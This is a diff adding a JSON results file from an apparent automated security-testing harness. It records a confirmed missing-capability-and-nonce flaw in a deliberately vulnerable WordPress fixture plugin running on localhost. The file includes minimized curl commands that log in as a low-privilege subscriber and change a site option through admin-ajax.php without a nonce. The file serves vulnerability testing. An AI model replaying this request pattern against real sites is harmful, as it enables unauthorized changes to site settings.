@@ -1,0 +1,64 @@
+{
+  "O6": {
+    "evidence": "fresh subscriber request with no nonce wrote eg_56750467b76bbac3 to option:eg_fixture_notice_message; anonymous control blocked",
+    "status": "supported"
+  },
+  "anonymous_control": {
+    "actor": "anonymous",
+    "body_preview": "0",
+    "guard_response": "wp_die_0",
+    "params": {
+      "action": "eg_fixture_update_notice",
+      "message": "eg_7e944ef38d72ee25"
+    },
+    "state_effect": false,
+    "status": 400
+  },
+  "classification": "missing_capability_and_nonce",
+  "contradictions": [],
+  "hypothesis_id": "H-b8606ce1ec8e",
+  "minimized": {
+    "actor": "eg_subscriber",
+    "curl": [
+      "curl.exe -s -c eg-cookies.txt -b eg-cookies.txt \"http://127.0.0.1:8080/wp-login.php\" --data-urlencode \"log=eg_subscriber\" --data-urlencode \"pwd=eg-sandbox-only\" --data-urlencode \"wp-submit=Log In\" --data-urlencode \"redirect_to=/\" --data-urlencode \"testcookie=1\"",
+      "curl.exe -s -b eg-cookies.txt -X POST \"http://127.0.0.1:8080/wp-admin/admin-ajax.php\" --data-urlencode \"action=eg_fixture_update_notice\" --data-urlencode \"message=eg_56750467b76bbac3\""
+    ],
+    "dropped": [
+      "nonce parameter",
+      "all non-template parameters"
+    ],
+    "nonce_mode": "absent",
+    "parameter": "message",
+    "params": {
+      "action": "eg_fixture_update_notice",
+      "message": "eg_56750467b76bbac3"
+    },
+    "token": "eg_56750467b76bbac3"
+  },
+  "mode": "state_minimized_replay",
+  "plugin_slug": "eg-fixture-authz-vuln",
+  "source_attempt": "subscriber_nonce_absent",
+  "source_nonce_mode": "absent",
+  "subscriber_replay": {
+    "actor": "eg_subscriber",
+    "body_preview": "{\"success\":true,\"data\":{\"saved\":true}}",
+    "guard_response": null,
+    "logged_in": true,
+    "nonce_available_on_form": false,
+    "nonce_sent": false,
+    "params": {
+      "action": "eg_fixture_update_notice",
+      "message": "eg_56750467b76bbac3"
+    },
+    "state_effect": true,
+    "status": 200
+  },
+  "template": {
+    "method": "POST",
+    "params": {
+      "action": "eg_fixture_update_notice"
+    },
+    "path": "/wp-admin/admin-ajax.php"
+  },
+  "verdict": "confirmed"
+}
